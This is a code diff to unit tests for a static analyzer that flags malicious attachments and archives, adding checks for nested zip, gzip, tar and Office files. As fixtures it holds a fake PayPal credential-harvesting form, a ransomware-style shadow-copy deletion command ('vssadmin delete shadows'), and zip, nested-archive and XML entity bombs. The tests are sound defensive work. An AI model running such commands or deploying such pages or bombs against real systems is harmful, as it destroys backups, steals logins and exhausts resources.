@@ -138,12 +138,11 @@ public sealed class StaticArtifactAnalyzerTests
     }
 
     [Fact]
-    public void OpenDocumentLinks_BecomeIndicators_AndOrdinaryArchivesAreOnlyListed()
+    public void OpenDocumentLinks_BecomeIndicators()
     {
         var body = "<office xmlns:xlink=\"http://www.w3.org/1999/xlink\"><a xlink:href=\"https://sign-in.cfd/odf\">Open</a></office>"u8.ToArray();
 
         Assert.Contains(Analyze("a.odt", Zip(("content.xml", body))).CarvedIocs, i => i.Value == "https://sign-in.cfd/odf");
-        Assert.Empty(Analyze("a.zip", Zip(("data/feed.xml", body))).CarvedIocs);
     }
 
     [Fact]
@@ -159,16 +158,58 @@ public sealed class StaticArtifactAnalyzerTests
     }
 
     [Fact]
+    public void FilesInArchives_AreAnalysedLikeAttachments()
+    {
+        var page = "<html><title>PayPal login</title><form action='https://collect.sign-in.cfd/p'><input type=password></form></html>"u8.ToArray();
+        var zip = Zip(("logo.png", [0x89, 0x50, 0x4E, 0x47, 0x0D, 0x0A, 0x1A, 0x0A, .. Noise(500)]), ("docs/Invoice.html", page));
+
+        foreach (var (name, content) in new (string, byte[])[]
+                 {
+                     ("a.zip", zip), ("a.zip", Zip(("inner.zip", zip))), ("a.html.gz", Gzip(page)), ("a.tgz", Gzip(Tar("Invoice.html", page))),
+                     ("a.docx", Office(("word/embeddings/Invoice.html", page))), ("a.docx", Office(("word/Invoice.html", page)))
+                 })
+        {
+            var result = Analyze(name, content);
+            var file = result.WithAttachments().Single(r => r.FileName is "Invoice.html" or "a.html");
+
+            Assert.Equal((ThreatVerdict.Malicious, ThreatVerdict.Malicious), (file.Verdict, result.Verdict));
+            Assert.Equal(Convert.ToHexStringLower(System.Security.Cryptography.SHA256.HashData(page)), file.Sha256);
+            Assert.NotNull(file.ContainedIn);
+            Assert.DoesNotContain(AttackTechniqueMapper.Map([], [.. result.WithAttachments()]), t => t.Id == "T1566.001");
+            Assert.Contains(result.CarvedIocs, i => i.Value == "https://collect.sign-in.cfd/p");
+        }
+    }
+
+    [Fact]
+    public void LargeArchive_ListsTheRiskiestFilesFirst_AndSaysWhatWasLeftOut()
+    {
+        var files = Enumerable.Range(0, 130).Select(i => ($"notes{i}.txt", "Meeting at ten."u8.ToArray())).ToArray();
+        files[60] = ("run.ps1", "vssadmin delete shadows /all /quiet"u8.ToArray());
+
+        var result = Analyze("a.zip", Zip(files));
+
+        Assert.Equal(("run.ps1", 10), (result.Attachments![0].FileName, result.Attachments.Count));
+        Assert.Contains(result.Findings, f => f.StartsWith("30 files in a.zip were not analysed") && f.Contains("may have been missed"));
+    }
+
+    [Fact]
     public void HostileArchives_AreHandledQuickly()
     {
         // 200 MB of zeros in a relationship file, a file that ends early, and an XML entity bomb
         var bomb = Office(("word/_rels/a.rels", new byte[200_000_000]));
         var truncated = Zip(("a.txt", Noise(5000)))[..3000];
         var documentBomb = Office(("word/a.xml", new byte[200_000_000]), ("word/b.xml", Encoding.ASCII.GetBytes(string.Concat(Enumerable.Repeat("<a b='://'>", 1_000_000)))));
+        var fileBombs = Zip(Enumerable.Range(0, 200).Select(i => ($"{i}.txt", new byte[1_000_000])).ToArray());
+        var nested = fileBombs;
+        for (var i = 0; i < 5; i++)
+        {
+            nested = Zip(("a.zip", nested), ("b.zip", nested), ("c.zip", nested));
+        }
+
         var entities = Office(("word/_rels/b.rels", "<!DOCTYPE r [<!ENTITY a \"aaaa\"><!ENTITY b \"&a;&a;&a;\">]><Relationships>&b;</Relationships>"u8.ToArray()));
         var elapsed = Stopwatch.StartNew();
 
-        foreach (var content in new[] { bomb, documentBomb, truncated, entities })
+        foreach (var content in new[] { bomb, documentBomb, truncated, entities, fileBombs, nested, Gzip(new byte[200_000_000]) })
         {
             Assert.NotEqual(ThreatVerdict.Malicious, Analyze("a.docx", content).Verdict);
         }
@@ -190,6 +231,28 @@ public sealed class StaticArtifactAnalyzerTests
 
     private static byte[] Word(string content) => Encoding.UTF8.GetBytes(
         $"<w:document xmlns:w=\"http://schemas.openxmlformats.org/wordprocessingml/2006/main\"><w:body><w:p>{content}</w:p></w:body></w:document>");
+
+    private static byte[] Gzip(byte[] content)
+    {
+        using var output = new MemoryStream();
+        using (var gzip = new GZipStream(output, CompressionLevel.Fastest))
+        {
+            gzip.Write(content);
+        }
+
+        return output.ToArray();
+    }
+
+    private static byte[] Tar(string name, byte[] content)
+    {
+        using var output = new MemoryStream();
+        using (var tar = new System.Formats.Tar.TarWriter(output, leaveOpen: true))
+        {
+            tar.WriteEntry(new System.Formats.Tar.PaxTarEntry(System.Formats.Tar.TarEntryType.RegularFile, name) { DataStream = new MemoryStream(content) });
+        }
+
+        return output.ToArray();
+    }
 
     private static byte[] Office(params (string Name, byte[] Content)[] parts) =>
         Zip([("[Content_Types].xml", "<Types/>"u8.ToArray()), ("word/document.xml", "<w/>"u8.ToArray()), .. parts]);
